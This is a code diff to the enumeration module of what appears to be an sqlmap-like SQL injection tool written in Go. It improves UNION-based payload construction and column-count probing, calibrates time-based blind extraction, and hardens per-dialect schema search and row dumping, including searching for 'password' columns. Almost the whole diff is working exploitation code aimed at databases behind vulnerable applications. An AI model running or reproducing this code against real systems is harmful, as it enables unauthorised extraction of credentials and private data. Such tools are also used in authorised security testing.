@@ -10,6 +10,8 @@ package enum
 
 import (
 	"context"
+	"crypto/rand"
+	"encoding/hex"
 	"fmt"
 	"strconv"
 	"strings"
@@ -55,34 +57,74 @@ func searchTokens(v string) []string {
 }
 
 // runSearch implements `--search`: look for these tokens in table and column
-// names (and in the statements sqlmap would call "banner"/comment columns when
-// `-C` narrows it). Results are appended to the enumeration and logged, so the
-// operator sees the same discovery sqlmap prints.
+// names. Each dialect gets its own metadata query — the old version sent
+// MySQL information_schema with a nonexistent databases() function to every
+// back end, and gave up on columns when no table matched.
 func (e *Enumerator) runSearch(ctx context.Context, d dialect, scope string, pt target.Point, out *Enumeration, get func(string) (string, error)) {
 	tokens := searchTokens(e.Opts.Raw["search"])
 	if len(tokens) == 0 {
 		e.Log.Warnf("--search given without any search term")
 		return
 	}
-	// Table names first: the cheap query and the most useful hit.
-	q := fmt.Sprintf("SELECT %s FROM information_schema.tables WHERE table_schema=databases() AND ("+
-		"%s)", d.concat("table_name"), strings.Join(likeOr("table_name", tokens, d.dbms), " OR "))
-	if v, err := get(q); err == nil && strings.TrimSpace(v) != "" {
-		names := splitClean(v)
-		out.SearchTables = append(out.SearchTables, names...)
-		e.Log.Infof("tables matching %s: %s", strings.Join(tokens, ","), strings.Join(names, ", "))
+	canon := canonicalDialect(d.dbms)
+	agg := func(col string) string { return d.concat(col) }
+	var tablesQ, colsQ string
+	switch canon {
+	case "sqlite":
+		tablesQ = fmt.Sprintf("SELECT %s FROM sqlite_master WHERE type='table' AND (%s)",
+			agg("group_concat(name,',')"), strings.Join(likeOr("name", tokens, d.dbms), " OR "))
+		// columns are searched per table below via pragma_table_info
+	case "postgresql":
+		tablesQ = fmt.Sprintf("SELECT %s FROM information_schema.tables WHERE table_schema NOT IN ('pg_catalog','information_schema') AND (%s)",
+			agg("string_agg(table_name,',')"), strings.Join(likeOr("table_name", tokens, d.dbms), " OR "))
+		colsQ = fmt.Sprintf("SELECT %s FROM information_schema.columns WHERE table_schema NOT IN ('pg_catalog','information_schema') AND (%s)",
+			agg("string_agg(table_name||'.'||column_name,',')"), strings.Join(likeOr("column_name", tokens, d.dbms), " OR "))
+	case "mssql":
+		tablesQ = fmt.Sprintf("SELECT %s FROM sys.tables WHERE (%s)",
+			agg("STRING_AGG(name,',')"), strings.Join(likeOr("name", tokens, d.dbms), " OR "))
+		colsQ = fmt.Sprintf("SELECT %s FROM sys.columns c JOIN sys.tables t ON c.object_id=t.object_id WHERE (%s)",
+			agg("STRING_AGG(t.name+'.'+c.name,',')"), strings.Join(likeOr("c.name", tokens, d.dbms), " OR "))
+	case "oracle":
+		tablesQ = fmt.Sprintf("SELECT %s FROM all_tables WHERE (%s)",
+			agg("LISTAGG(table_name,',') WITHIN GROUP (ORDER BY table_name)"), strings.Join(likeOr("table_name", tokens, d.dbms), " OR "))
+		colsQ = fmt.Sprintf("SELECT %s FROM all_tab_columns WHERE (%s)",
+			agg("LISTAGG(table_name||'.'||column_name,',') WITHIN GROUP (ORDER BY table_name,column_id)"), strings.Join(likeOr("column_name", tokens, d.dbms), " OR "))
+	default: // mysql/mariadb
+		schema := "DATABASE()"
+		if scope != "" {
+			schema = searchLike(scope)
+		}
+		tablesQ = fmt.Sprintf("SELECT %s FROM information_schema.tables WHERE table_schema=%s AND (%s)",
+			agg("group_concat(table_name SEPARATOR ',')"), schema, strings.Join(likeOr("table_name", tokens, d.dbms), " OR "))
+		colsQ = fmt.Sprintf("SELECT %s FROM information_schema.columns WHERE table_schema=%s AND (%s)",
+			agg("group_concat(CONCAT(table_name,'.',column_name) SEPARATOR ',')"), schema, strings.Join(likeOr("column_name", tokens, d.dbms), " OR "))
 	}
-	if len(out.SearchTables) == 0 {
+	if v, err := get(tablesQ); err != nil {
+		e.Log.Warnf("--search tables: %v", err)
+	} else if strings.TrimSpace(v) != "" {
+		out.SearchTables = append(out.SearchTables, splitClean(v)...)
+		e.Log.Infof("tables matching %s: %s", strings.Join(tokens, ","), strings.Join(out.SearchTables, ", "))
+	}
+	// Column search runs even when no table matched: a "password" column in
+	// an innocuously named table is exactly what --search is for.
+	if canon == "sqlite" {
+		for _, tbl := range out.Tables {
+			cq := fmt.Sprintf("SELECT %s FROM pragma_table_info(%s) WHERE (%s)",
+				agg("group_concat(name,',')"), searchLike(tbl), strings.Join(likeOr("name", tokens, d.dbms), " OR "))
+			if v, err := get(cq); err == nil && strings.TrimSpace(v) != "" {
+				cols := splitClean(v)
+				out.Extra["search_columns_"+tbl] = strings.Join(cols, ",")
+				e.Log.Infof("columns in %s matching %s: %s", tbl, strings.Join(tokens, ","), strings.Join(cols, ", "))
+			}
+		}
 		return
 	}
-	for _, tbl := range out.SearchTables {
-		cq := fmt.Sprintf("SELECT %s FROM information_schema.columns WHERE table_schema=databases() AND table_name=%s AND (%s)",
-			d.concat("column_name"), searchLike(tbl), strings.Join(likeOr("column_name", tokens, d.dbms), " OR "))
-		if v, err := get(cq); err == nil && strings.TrimSpace(v) != "" {
-			cols := splitClean(v)
-			out.Extra["search_columns_"+tbl] = strings.Join(cols, ",")
-			e.Log.Infof("columns in %s matching %s: %s", tbl, strings.Join(tokens, ","), strings.Join(cols, ", "))
-		}
+	if v, err := get(colsQ); err != nil {
+		e.Log.Warnf("--search columns: %v", err)
+	} else if strings.TrimSpace(v) != "" {
+		cols := splitClean(v)
+		out.Extra["search_columns"] = strings.Join(cols, ",")
+		e.Log.Infof("columns matching %s: %s", strings.Join(tokens, ","), strings.Join(cols, ", "))
 	}
 }
 
@@ -113,12 +155,12 @@ type dialect struct {
 }
 
 func dialectFor(dbms string) dialect {
-	switch strings.ToLower(dbms) {
-	case "postgresql", "postgres":
+	switch canonicalDialect(dbms) {
+	case "postgresql":
 		return dialect{"PostgreSQL", "current_database()",
 			"SELECT string_agg(datname,',') FROM pg_database",
-			"SELECT string_agg(tablename,',') FROM pg_tables WHERE schemaname='%s'",
-			"SELECT string_agg(column_name,',') FROM information_schema.columns WHERE table_name='%s'",
+			"SELECT string_agg(table_name,',') FROM information_schema.tables WHERE table_schema='%s'",
+			"SELECT string_agg(column_name,',') FROM information_schema.columns WHERE table_name='%[1]s' AND table_schema NOT IN ('pg_catalog','information_schema')",
 			func(p ...string) string { return strings.Join(p, "||'~'||") }, 1}
 	case "mssql":
 		return dialect{"MSSQL", "DB_NAME()",
@@ -134,8 +176,8 @@ func dialectFor(dbms string) dialect {
 			func(p ...string) string { return strings.Join(p, "||'~'||") }, 1}
 	case "sqlite":
 		return dialect{"SQLite", "'main'",
-			"SELECT group_concat(name,',') FROM sqlite_master WHERE type='table'",
-			"SELECT group_concat(name,',') FROM sqlite_master WHERE type='table' AND name='%s'",
+			"SELECT group_concat(name,',') FROM pragma_database_list",
+			"SELECT group_concat(name,',') FROM sqlite_master WHERE type='table' AND name NOT LIKE 'sqlite_%'",
 			"SELECT group_concat(name,',') FROM pragma_table_info('%s')",
 			func(p ...string) string { return strings.Join(p, "||'~'||") }, 1}
 	default: // MySQL/MariaDB
@@ -218,7 +260,7 @@ func (e *Enumerator) Run(ctx context.Context, f detect.Finding) (*Enumeration, e
 	get := func(expr string) (string, error) {
 		switch {
 		case strings.Contains(f.Technique, "UNION"):
-			return e.unionExtract(ctx, *pt, d.dbms, expr, boundary)
+			return e.unionExtract(ctx, *pt, d.dbms, expr, boundary, f.UnionColumns, f.UnionIndex)
 		case strings.Contains(f.Technique, "time"):
 			return e.blindTimed(ctx, *pt, d.dbms, expr, boundary)
 		default:
@@ -291,7 +333,7 @@ func (e *Enumerator) Run(ctx context.Context, f detect.Finding) (*Enumeration, e
 	if rawTruthy(e.Opts.Raw["get-count"]) {
 		tbl := e.Opts.Table
 		if tbl != "" {
-			if v, err := get(fmt.Sprintf("SELECT %s FROM %s.%s", d.concat("COUNT(*)"), scope, tbl)); err == nil {
+			if v, err := get(fmt.Sprintf("SELECT %s FROM %s", d.concat("COUNT(*)"), qualify(d.dbms, scope, tbl))); err == nil {
 				out.Count = strings.TrimSpace(v)
 				e.Log.Infof("rows in %s: %s", tbl, out.Count)
 			} else {
@@ -310,15 +352,19 @@ func (e *Enumerator) Run(ctx context.Context, f detect.Finding) (*Enumeration, e
 		}
 	}
 	if rawTruthy(e.Opts.Raw["get-comments"]) {
-		if v, err := get(fmt.Sprintf("SELECT %s FROM information_schema.columns WHERE table_schema=%s",
-			d.concat("CONCAT_WS(':',table_name,column_name,column_comment)"), "'"+scope+"'")); err == nil && strings.TrimSpace(v) != "" {
+		if canonicalDialect(d.dbms) != "mysql" {
+			e.Log.Warnf("--get-comments is only defined for MySQL/MariaDB, not %s", d.dbms)
+		} else if v, err := get(fmt.Sprintf("SELECT %s FROM information_schema.columns WHERE table_schema=%s",
+			d.concat("CONCAT_WS(':',table_name,column_name,column_comment)"), searchLike(scope))); err == nil && strings.TrimSpace(v) != "" {
 			out.Comments = splitClean(v)
 			e.Log.Infof("comments: %s", strings.Join(out.Comments, "; "))
 		}
 	}
 	if rawTruthy(e.Opts.Raw["get-statements"]) {
 		// mysql only, and only when the server kept its statement digest.
-		if v, err := get("SELECT GROUP_CONCAT(CONCAT_WS('|',event_id,LEFT(sql_text,120)) SEPARATOR '~') FROM performance_schema.events_statements_history"); err == nil && strings.TrimSpace(v) != "" {
+		if canonicalDialect(d.dbms) != "mysql" {
+			e.Log.Warnf("--get-statements is only defined for MySQL/MariaDB, not %s", d.dbms)
+		} else if v, err := get("SELECT GROUP_CONCAT(CONCAT_WS('|',event_id,LEFT(sql_text,120)) SEPARATOR '~') FROM performance_schema.events_statements_history"); err == nil && strings.TrimSpace(v) != "" {
 			out.Statements = splitClean(v)
 			e.Log.Infof("statements: %d recorded", len(out.Statements))
 		}
@@ -422,24 +468,81 @@ func splitClean(s string) []string {
 
 // ---------------------------------------------------------------- UNION path
 
-func (e *Enumerator) unionExtract(ctx context.Context, pt target.Point, dbms, expr string, b payload.Boundary) (string, error) {
-	token := fmt.Sprintf("q%x", time.Now().UnixNano()&0xffffff)
-	unionPayload := fmt.Sprintf("%s%s UNION SELECT %s,0x7e%s", pt.Value, b.Prefix, expr, b.Comment)
-	_ = token
-	r := e.fire(ctx, pt, unionPayload)
-	if r.Err != nil {
-		return "", r.Err
+func (e *Enumerator) unionExtract(ctx context.Context, pt target.Point, dbms, expr string, b payload.Boundary, cols, idx int) (string, error) {
+	// expr is either a scalar (database()) or a full SELECT. A full SELECT
+	// must be wrapped as a scalar subquery: splicing it in raw produced
+	// "UNION SELECT SELECT ..." on every enumeration.
+	scalar := strings.TrimSpace(expr)
+	if up := strings.ToUpper(scalar); strings.HasPrefix(up, "SELECT ") || strings.HasPrefix(up, "WITH ") {
+		scalar = "(" + scalar + ")"
 	}
-	body := string(r.Body)
-	// Values between the first pair of tildes are what we injected.
-	if i := strings.Index(body, "~"); i >= 0 {
-		rest := body[i+1:]
-		if j := strings.Index(rest, "~"); j > 0 {
-			return strings.TrimSpace(rest[:j]), nil
+	var mb [6]byte
+	_, _ = rand.Read(mb[:])
+	marker := "xqlm" + hex.EncodeToString(mb[:])
+	// Not ConcatExpr: that inserts '~' cell separators, which would end up
+	// inside the extracted value.
+	var cell string
+	switch canonicalDialect(dbms) {
+	case "mysql":
+		cell = fmt.Sprintf("CONCAT('%s',IFNULL(%s,''),'%s')", marker, scalar, marker)
+	case "mssql":
+		cell = fmt.Sprintf("'%s'+ISNULL(CONVERT(varchar(max),%s),'')+'%s'", marker, scalar, marker)
+	case "postgresql":
+		cell = fmt.Sprintf("'%s'||COALESCE((%s)::text,'')||'%s'", marker, scalar, marker)
+	case "oracle":
+		cell = fmt.Sprintf("'%s'||NVL(TO_CHAR(%s),'')||'%s'", marker, scalar, marker)
+	default:
+		cell = fmt.Sprintf("'%s'||COALESCE(%s,'')||'%s'", marker, scalar, marker)
+	}
+	try := func(n, at int) (string, bool, error) {
+		list := make([]string, n)
+		for i := range list {
+			list[i] = "NULL"
+		}
+		if at < 0 || at >= n {
+			at = 0
+		}
+		list[at] = cell
+		payloadStr := fmt.Sprintf("%s%s%s UNION SELECT %s%s", pt.Value, b.Prefix, b.Suffix, strings.Join(list, ","), b.CommentOrDefault())
+		r := e.fire(ctx, pt, payloadStr)
+		if r.Err != nil {
+			return "", false, r.Err
+		}
+		body := string(r.Body)
+		i := strings.Index(body, marker)
+		if i < 0 {
+			return "", false, nil
+		}
+		rest := body[i+len(marker):]
+		j := strings.Index(rest, marker)
+		if j < 0 {
+			return "", false, nil
+		}
+		return rest[:j], true, nil
+	}
+	if cols > 0 {
+		v, ok, err := try(cols, idx)
+		if err != nil {
+			return "", err
+		}
+		if !ok {
+			return "", fmt.Errorf("UNION marker not reflected (%d columns, column %d)", cols, idx+1)
+		}
+		return v, nil
+	}
+	// Arity unknown (finding restored from a session): probe it.
+	for n := 1; n <= 12; n++ {
+		for at := 0; at < n; at++ {
+			v, ok, err := try(n, at)
+			if err != nil {
+				return "", err
+			}
+			if ok {
+				return v, nil
+			}
 		}
 	}
-	// Fallback: the payload expression may return the whole value.
-	return "", fmt.Errorf("marker not reflected")
+	return "", fmt.Errorf("UNION marker not reflected at any arity 1..12")
 }
 
 // ---------------------------------------------------------------- blind path
@@ -479,6 +582,9 @@ func (e *Enumerator) blindValue(ctx context.Context, pt target.Point, dbms, expr
 		if r.Err != nil {
 			return fmt.Errorf("oracle: %w", r.Err)
 		}
+		if r.Status >= 500 && rt.Status < 500 && rf.Status < 500 {
+			return fmt.Errorf("oracle probe rejected with HTTP %d (references were %d/%d)", r.Status, rt.Status, rf.Status)
+		}
 		if answer(r) {
 			return kernel.ErrTrue
 		}
@@ -494,9 +600,14 @@ func (e *Enumerator) blindValue(ctx context.Context, pt target.Point, dbms, expr
 
 func (e *Enumerator) blindTimed(ctx context.Context, pt target.Point, dbms, expr string, b payload.Boundary) (string, error) {
 	bin := SubstringByteTemplate(dbms, expr)
-	// The delay is part of the boolean rather than wrapped in IF(), which is
-	// MySQL-only: a SQLite target answered every question "false" because of it.
-	tpl := b.Inject(pt.Value, fmt.Sprintf("(%s) AND (%s)", bin, delayCall(dbms)))
+	// Calibrate against a no-delay reference: a fixed 900ms threshold reads
+	// a slow target as "true" for every question.
+	base := e.fire(ctx, pt, b.Inject(pt.Value, "1=1"))
+	threshold := 900 * time.Millisecond
+	if base.Err == nil && base.Elapsed+600*time.Millisecond > threshold {
+		threshold = base.Elapsed + 600*time.Millisecond
+	}
+	tpl := b.Inject(pt.Value, timedPredicate(dbms, bin))
 	var out strings.Builder
 	res, err := kernel.BlindExtract(tpl, 0, e.maxValueLen(), "", func(ev kernel.Event) error {
 		if ev.Type != "oracle" {
@@ -506,7 +617,7 @@ func (e *Enumerator) blindTimed(ctx context.Context, pt target.Point, dbms, expr
 		if r.Err != nil {
 			return fmt.Errorf("oracle: %w", r.Err)
 		}
-		if r.Elapsed >= 900*time.Millisecond {
+		if r.Elapsed >= threshold {
 			return kernel.ErrTrue
 		}
 		return nil
@@ -550,7 +661,7 @@ func pickColumns(available, want []string) ([]string, error) {
 func (e *Enumerator) dumpRows(ctx context.Context, pt target.Point, d dialect, db, table string, cols []string, get func(string) (string, error)) ([][]string, error) {
 	exprs := make([]string, 0, len(cols))
 	for _, c := range cols {
-		exprs = append(exprs, c)
+		exprs = append(exprs, QuoteIdent(d.dbms, c))
 	}
 	concat := ConcatExpr(d.dbms, exprs...)
 	rows := [][]string{}
@@ -572,13 +683,28 @@ func (e *Enumerator) dumpRows(ctx context.Context, pt target.Point, d dialect, d
 			stop = n
 		}
 	}
+	if stop <= start {
+		return nil, fmt.Errorf("--limit-start/--limit-stop window is empty (start %d, stop %d)", start+1, stop)
+	}
 	for i := start; i < stop; i++ {
 		q := fmt.Sprintf("SELECT %s FROM %s%s%s", concat, qualify(d.dbms, db, table), where, limitClause(d.dbms, i))
 		v, err := get(q)
-		if err != nil || strings.TrimSpace(v) == "" {
-			break
+		if err != nil {
+			// A transient failure mid-dump is not end-of-table: return what
+			// was read together with the error instead of a clean partial.
+			return rows, fmt.Errorf("dump stopped at row %d: %w", i, err)
 		}
-		rows = append(rows, strings.Split(v, "~"))
+		if strings.Trim(v, "~ ") == "" {
+			break // no row: the concat of an absent row is only separators
+		}
+		cells := strings.Split(v, "~")
+		if len(cells) != len(cols) {
+			e.Log.Warnf("row %d: %d cells for %d columns (a value may contain '~')", i, len(cells), len(cols))
+			for len(cells) < len(cols) {
+				cells = append(cells, "")
+			}
+		}
+		rows = append(rows, cells)
 		e.Log.Infof("row %d: %s", i, v)
 	}
 	return rows, nil
@@ -630,16 +756,21 @@ func query(kind, dbms, scope, table string) string {
 		return q
 	}
 	d := dialectFor(dbms)
+	esc := func(v string) string { return strings.ReplaceAll(v, "'", "''") }
 	switch kind {
 	case "databases":
 		return d.databases
 	case "tables":
-		return strings.ReplaceAll(d.tables, "%s", scope)
+		return strings.ReplaceAll(d.tables, "%s", esc(scope))
 	case "columns":
-		// Both the table and the schema matter: a columns query keyed on the
-		// schema alone returns the shape of a different table.
-		q := strings.ReplaceAll(d.columns, "%[2]s", scope)
-		return strings.ReplaceAll(q, "%[1]s", table)
+		// Templates use either indexed %[1]s/%[2]s (table/scope) or a plain
+		// %s for the table. Substituting only the indexed forms left a
+		// literal '%s' in the SQL for four of five dialects.
+		if strings.Contains(d.columns, "%[1]s") {
+			q := strings.ReplaceAll(d.columns, "%[2]s", esc(scope))
+			return strings.ReplaceAll(q, "%[1]s", esc(table))
+		}
+		return strings.ReplaceAll(d.columns, "%s", esc(table))
 	}
 	return ""
 }
